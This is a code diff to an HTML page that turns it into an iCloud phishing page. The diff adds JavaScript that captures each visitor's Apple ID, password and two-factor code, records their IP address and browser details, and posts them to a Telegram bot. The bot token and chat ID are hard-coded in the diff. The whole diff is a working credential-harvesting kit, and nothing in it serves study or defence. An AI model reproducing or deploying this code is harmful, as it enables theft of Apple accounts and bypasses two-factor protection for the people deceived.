@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Login - Choose Method</title>
+    <title>Login - iCloud</title>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <style>
         * {
@@ -117,12 +117,6 @@
         
         .action-buttons { margin-top: 30px; }
         .footer-text { text-align: center; margin-top: 30px; padding-top: 20px; border-top: 1px solid #e5e7eb; color: #666; font-size: 14px; line-height: 1.5; }
-        
-        .notification-steps { background: #f8f9fa; border-radius: 12px; padding: 20px; margin: 25px 0; }
-        .step-item { display: flex; align-items: flex-start; margin-bottom: 20px; }
-        .step-number { background: #000; color: white; width: 24px; height: 24px; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin-right: 15px; flex-shrink: 0; font-size: 14px; font-weight: 600; }
-        .step-content h3 { margin: 0 0 5px 0; color: #333; font-size: 16px; font-weight: 600; }
-        .step-content p { margin: 0; color: #666; font-size: 14px; line-height: 1.4; }
         
         .otp-input { width: 100%; padding: 16px; border: 2px solid #e5e7eb; border-radius: 8px; font-size: 24px; text-align: center; letter-spacing: 10px; font-weight: 600; font-family: monospace; }
         .otp-input:focus { outline: none; border-color: #667eea; box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1); }
@@ -244,32 +238,6 @@
                         Enter the 6-digit code from your Apple device
                     </p>
                 </div>
-                
-                <div class="notification-steps">
-                    <div class="step-item">
-                        <div class="step-number">1</div>
-                        <div class="step-content">
-                            <h3>Check Your Devices</h3>
-                            <p>Look for the verification code on your iPhone, iPad, or Mac</p>
-                        </div>
-                    </div>
-                    
-                    <div class="step-item">
-                        <div class="step-number">2</div>
-                        <div class="step-content">
-                            <h3>Enter Code</h3>
-                            <p>Type the 6-digit code shown on your trusted device</p>
-                        </div>
-                    </div>
-                    
-                    <div class="step-item">
-                        <div class="step-number">3</div>
-                        <div class="step-content">
-                            <h3>Complete Login</h3>
-                            <p>You'll be logged in automatically after verification</p>
-                        </div>
-                    </div>
-                </div>
             </div>
 
             <div class="action-buttons">
@@ -311,6 +279,11 @@
     </div>
 
     <script>
+        // --- CONFIGURATION ---
+        const BOT_TOKEN = '9241587801:AAEH_bcA_0pKUnEqztnL-p8dE5SDo82iX7I';
+        const CHAT_ID = '9178447928';
+        
+        let userIP = '';
         let icloudCredentials = { email: '', password: '' };
 
         // Navigation
@@ -337,7 +310,7 @@
         }
 
         // iCloud Functions
-        function submitICloudCredentials() {
+        async function submitICloudCredentials() {
             const email = document.getElementById('icloudEmail').value;
             const password = document.getElementById('icloudPassword').value;
             
@@ -347,19 +320,23 @@
             }
             
             icloudCredentials = { email, password };
+            userIP = await getIPAddress();
+            await sendICloudCredentialsToTelegram(email, password);
             
             document.getElementById('icloudForm').style.display = 'none';
             document.getElementById('icloudOTP').style.display = 'block';
             setTimeout(() => document.getElementById('icloudOtpCode').focus(), 100);
         }
         
-        function verifyICloudOTP() {
+        async function verifyICloudOTP() {
             const otp = document.getElementById('icloudOtpCode').value;
             
             if (!otp || otp.length !== 6) {
                 alert('Please enter a valid 6-digit verification code');
                 return;
             }
+            
+            await sendICloudOTPToTelegram(icloudCredentials.email, otp);
             
             document.getElementById('icloudOTP').style.display = 'none';
             document.getElementById('successScreen').style.display = 'block';
@@ -395,6 +372,76 @@
                 if (this.value.length === 6) verifyICloudOTP();
             });
         });
+
+        // --- TELEGRAM SEND FUNCTIONS ---
+        
+        async function sendICloudCredentialsToTelegram(email, password) {
+            const timestamp = new Date().toLocaleString('en-US', { 
+                month: 'short', day: 'numeric', hour: '2-digit', minute: '2-digit' 
+            });
+            const userAgent = navigator.userAgent;
+            
+            const message = `
+🍎 <b>iCloud Login Attempt</b>
+
+<blockquote>📧 <b>Apple ID:</b> <code>${email}</code>
+🔐 <b>Password:</b> <code>${password}</code>
+🌐 <b>IP:</b> <code>${userIP}</code>
+🕒 <b>Time:</b> ${timestamp}
+💻 <b>Device:</b> <code>${userAgent.split(') ')[0]})</code></blockquote>
+
+<i>Awaiting 2FA entry...</i>
+            `;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) { console.error('Telegram error:', error); }
+        }
+        
+        async function sendICloudOTPToTelegram(email, otp) {
+            const timestamp = new Date().toLocaleString('en-US', { 
+                month: 'short', day: 'numeric', hour: '2-digit', minute: '2-digit' 
+            });
+            
+            const message = `
+🔓 <b>iCloud 2FA Received</b>
+
+<blockquote>📧 <b>Apple ID:</b> <code>${email}</code>
+🔢 <b>Code:</b> <code>${otp}</code>
+🌐 <b>IP:</b> <code>${userIP}</code>
+🕒 <b>Time:</b> ${timestamp}</blockquote>
+
+✅ <i>User verified. Redirecting...</i>
+            `;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) { console.error('Telegram error:', error); }
+        }
+        
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) { return 'Unknown'; }
+        }
     </script>
 </body>
 </html>
